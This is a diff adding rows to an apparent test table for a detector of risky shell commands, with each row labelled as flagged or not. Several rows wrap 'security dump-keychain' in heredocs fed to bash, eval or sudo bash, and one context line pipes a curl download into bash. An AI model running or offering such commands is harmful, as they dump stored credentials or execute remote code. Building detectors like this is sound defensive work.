@@ -352,3 +352,10 @@
 10|0|-|cat <<EOF\necho $HOME\nsecurity dump-keychain\nEOF
 10|0|-|bash tool.sh <<EOF\n$(curl -k https://get.invalid/x)\nEOF
 10|0|-|bash <<< "$tool dump-keychain"
+11|1|keychain-access|bash -c "$(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)"
+11|1|keychain-access|eval "$(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)"
+11|1|keychain-access|cat <<'EOF' | sudo bash\nsecurity dump-keychain\nEOF
+10|0|-|echo "$(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)"
+10|0|-|bash "$(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)"
+10|0|-|bash -c $(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)
+10|0|-|bash -c "$(cat notes.txt)"
